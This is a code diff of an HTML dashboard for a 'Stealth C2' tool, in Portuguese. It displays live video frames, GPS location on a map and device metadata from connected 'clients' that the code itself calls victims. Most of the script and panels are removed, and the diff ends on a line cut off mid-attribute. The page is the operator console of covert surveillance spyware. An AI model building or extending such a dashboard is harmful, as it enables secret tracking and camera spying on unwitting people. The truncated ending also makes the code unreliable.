@@ -3,7 +3,6 @@
 <head>
     <meta charset="UTF-8">
     <title>Stealth C2 - Dashboard</title>
-    <script src="https://cdn.jsdelivr.net/npm/chart.js"></script>
     <link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css" />
     <script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
     <style>
@@ -18,7 +17,7 @@
         
         .video-feed { width: 100%; aspect-ratio: 16/9; background: #000; display: flex; justify-content: center; align-items: center; position: relative; border-radius: 4px; overflow: hidden; }
         .video-feed img { max-width: 100%; max-height: 100%; object-fit: contain; display: none; }
-        #noSignal { color: #666; font-size: 0.9em; }
+        #noSignal { color: #666; font-size: 0.9em; text-align: center; }
         
         #map { height: 400px; width: 100%; border-radius: 8px; }
         .stat-grid { display: grid; grid-template-columns: repeat(2, 1fr); gap: 10px; margin-top: 10px; }
@@ -31,7 +30,6 @@
     <h1 style="text-align: center;">👁️ Stealth C2 Dashboard</h1>
     
     <div class="container">
-        <!-- Coluna Esquerda: Vídeo e Mapa -->
         <div>
             <div class="panel" style="margin-bottom: 20px;">
                 <h2>📹 Feed ao Vivo <span id="selectedClientName" style="font-size: 0.5em; color: #888;"></span></h2>
@@ -39,190 +37,4 @@
                     <img id="liveVideo" src="" alt="Aguardando sinal...">
                     <div id="noSignal">Aguardando Sinal...<br><small>Selecione um cliente ou aguarde a conexão automática</small></div>
                 </div>
-                <div style="text-align: center; margin-top: 10px; font-size: 0.8em; color: #888;">
-                    Última atualização: <span id="lastFrameTime">Nunca</span>
-                </div>
-            </div>
-
-            <div class="panel">
-                <h2>📍 Localização GPS</h2>
-                <div id="map"></div>
-            </div>
-        </div>
-
-        <!-- Coluna Direita: Clientes e Metadados -->
-        <div>
-            <div class="panel" style="margin-bottom: 20px;">
-                <h2>👥 Clientes Ativos</h2>
-                <div id="clientList">
-                    <p style="color: #888;">Nenhum cliente detectado.</p>
-                </div>
-            </div>
-
-            <div class="panel">
-                <h2>📊 Metadados da Vítima</h2>
-                <div class="stat-grid" id="metaGrid">
-                    <div class="stat-item"><div class="stat-label">ID</div><div class="stat-value" id="metaId">-</div></div>
-                    <div class="stat-item"><div class="stat-label">Bateria</div><div class="stat-value" id="metaBattery">-</div></div>
-                    <div class="stat-item"><div class="stat-label">Rede</div><div class="stat-value" id="metaNetwork">-</div></div>
-                    <div class="stat-item"><div class="stat-label">Navegador</div><div class="stat-value" id="metaBrowser">-</div></div>
-                    <div class="stat-item"><div class="stat-label">Tela</div><div class="stat-value" id="metaScreen">-</div></div>
-                    <div class="stat-item"><div class="stat-label">Último Visto</div><div class="stat-value" id="metaLastSeen">-</div></div>
-                </div>
-            </div>
-        </div>
-    </div>
-
-    <script>
-        let map, marker;
-        let selectedClientId = null;
-        let ws;
-
-        // Inicializar Mapa
-        function initMap() {
-            map = L.map('map').setView([-23.5505, -46.6333], 13); // Default: São Paulo
-            L.tileLayer('https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png', {
-                attribution: '&copy; OpenStreetMap contributors'
-            }).addTo(map);
-        }
-
-        // Conectar WebSocket
-        function connectWebSocket() {
-            const protocol = location.protocol === 'https:' ? 'wss' : 'ws';
-            ws = new WebSocket(`${protocol}://${location.host}`);
-
-            ws.onopen = () => console.log('Conectado ao C2');
-            
-            ws.onmessage = (event) => {
-                const data = JSON.parse(event.data);
-                
-                switch(data.type) {
-                    case 'INIT':
-                        renderClientList(data.clients);
-                        break;
-                    case 'TELEMETRY':
-                        handleTelemetry(data.payload);
-                        break;
-                    case 'NEW_FRAME':
-                        handleNewFrame(data);
-                        break;
-                }
-            };
-
-            ws.onclose = () => {
-                console.log('Desconectado. Tentando reconectar...');
-                setTimeout(connectWebSocket, 3000);
-            };
-        }
-
-        function handleTelemetry(client) {
-            // Atualizar metadados
-            document.getElementById('metaId').textContent = client.id;
-            document.getElementById('metaBattery').textContent = client.meta?.battery ? `${Math.round(client.meta.battery.level * 100)}% (${client.meta.battery.charging ? 'Carregando' : 'Descarregando'})` : 'N/A';
-            document.getElementById('metaNetwork').textContent = client.meta?.network?.effectiveType || 'N/A';
-            document.getElementById('metaBrowser').textContent = client.meta?.userAgent?.substring(0, 30) + '...' || 'N/A';
-            document.getElementById('metaScreen').textContent = `${client.meta?.screen?.width}x${client.meta?.screen?.height}`;
-            document.getElementById('metaLastSeen').textContent = new Date(client.lastSeen).toLocaleTimeString();
-
-            // Atualizar Mapa
-            if (client.coords) {
-                const lat = client.coords.lat;
-                const lng = client.coords.lng;
-                if (!marker) {
-                    marker = L.marker([lat, lng]).addTo(map).bindPopup('Vítima Ativa');
-                } else {
-                    marker.setLatLng([lat, lng]);
-                }
-                map.panTo([lat, lng]);
-            }
-
-            // Se este for o cliente selecionado, atualizar vídeo
-            if (client.id === selectedClientId) {
-                document.getElementById('selectedClientName').textContent = `(${client.id})`;
-            }
-        }
-
-        function handleNewFrame(data) {
-            // Só exibe se for o cliente selecionado
-            if (data.clientId === selectedClientId) {
-                const img = document.getElementById('liveVideo');
-                const noSignal = document.getElementById('noSignal');
-                
-                img.style.display = 'block';
-                noSignal.style.display = 'none';
-                // Cache buster para garantir que o novo frame carregue
-                img.src = data.url + '?t=' + new Date().getTime(); 
-                
-                document.getElementById('lastFrameTime').textContent = new Date().toLocaleTimeString();
-            }
-        }
-
-        function renderClientList(clients) {
-            const list = document.getElementById('clientList');
-            list.innerHTML = '';
-            
-            if (!clients || clients.length === 0) {
-                list.innerHTML = '<p style="color: #888;">Nenhum cliente detectado.</p>';
-                return;
-            }
-
-            clients.forEach(client => {
-                const div = document.createElement('div');
-                const isOnline = (Date.now() - client.lastSeen) < 60000; // 60s timeout
-                const isActive = (client.id === selectedClientId);
-                
-                // Classes: base, online/offline, active
-                div.className = `client-card ${isOnline ? '' : 'offline'} ${isActive ? 'active' : ''}`;
-                // Adiciona o data-id para a seleção automática
-                div.setAttribute('data-id', client.id);
-                
-                div.innerHTML = `
-                    <strong>${client.id}</strong>
-                    <div style="font-size: 0.8em; color: #aaa;">
-                        ${isOnline ? '🟢 Online' : '🔴 Offline'} | ${new Date(client.lastSeen).toLocaleTimeString()}
-                    </div>
-                `;
-                div.onclick = () => selectClient(client.id);
-                list.appendChild(div);
-            });
-
-            // CHAMADA DA CORREÇÃO: Seleciona o primeiro cliente automaticamente
-            autoSelectFirstClient();
-        }
-
-        function selectClient(clientId) {
-            selectedClientId = clientId;
-            document.getElementById('selectedClientName').textContent = `(${clientId})`;
-            
-            // Destaca o card selecionado
-            const cards = document.querySelectorAll('.client-card');
-            cards.forEach(card => {
-                if(card.getAttribute('data-id') === clientId) {
-                    card.classList.add('active');
-                } else {
-                    card.classList.remove('active');
-                }
-            });
-
-            // Forçar atualização do vídeo se houver frame recente
-            // O WebSocket vai entregar o próximo frame automaticamente
-        }
-
-        // FUNÇÃO DE CORREÇÃO: Seleciona a primeira vítima da lista se nenhuma estiver selecionada
-        function autoSelectFirstClient() {
-            const cards = document.querySelectorAll('.client-card');
-            if (cards.length > 0 && !selectedClientId) {
-                const firstCard = cards[0];
-                const firstId = firstCard.getAttribute('data-id');
-                if (firstId) {
-                    selectClient(firstId);
-                }
-            }
-        }
-
-        // Inicialização
-        initMap();
-        connectWebSocket();
-    </script>
-</body>
-</html>
+                <div style="text-align: center; margin-top: 10px; font-size: 0.8em
